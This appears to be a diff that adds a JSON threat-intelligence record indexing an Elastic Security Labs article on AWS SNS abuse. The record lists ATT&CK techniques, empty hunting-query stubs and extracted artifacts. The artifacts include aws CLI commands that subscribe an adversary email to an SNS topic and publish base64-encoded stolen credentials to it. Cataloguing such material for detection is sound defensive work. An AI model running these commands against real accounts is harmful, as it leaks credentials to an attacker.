@@ -1,0 +1,55 @@
+{
+ "id": "2025-03-13-elastic-labs-aws-sns-abuse-data-exfiltration-and-phishing",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "AWS SNS Abuse: Data Exfiltration and Phishing",
+ "url": "https://www.elastic.co/security-labs/threat-command/aws-sns-abuse",
+ "published": "2025-03-13",
+ "summary": "During a recent internal collaboration, we dug into publicly known SNS abuse attempts and our knowledge of the data source to develop detection capabilities.",
+ "techniques": [
+  "T1608",
+  "T1567",
+  "T1530",
+  "T1660"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Hunting Query (ES|QL)",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "Hunting Query (ES|QL)",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "Hunting Query (ES|QL)",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "aws sns subscribe --topic-arn \"$TOPIC_ARN\" --protocol email --notification-endpoint \"adversary@protonmail.com\"",
+   "program": "aws",
+   "section": "The Workflow in Practice: Exfiltrating Sensitive Credentials"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/stolen_creds.txt",
+   "section": "The Workflow in Practice: Exfiltrating Sensitive Credentials"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "aws sns publish --topic-arn \"$TOPIC_ARN\" --message \"$BASE64_CONTENT\" --subject \"Encoded Credentials from EC2\"",
+   "program": "aws",
+   "section": "The Workflow in Practice: Exfiltrating Sensitive Credentials"
+  }
+ ]
+}
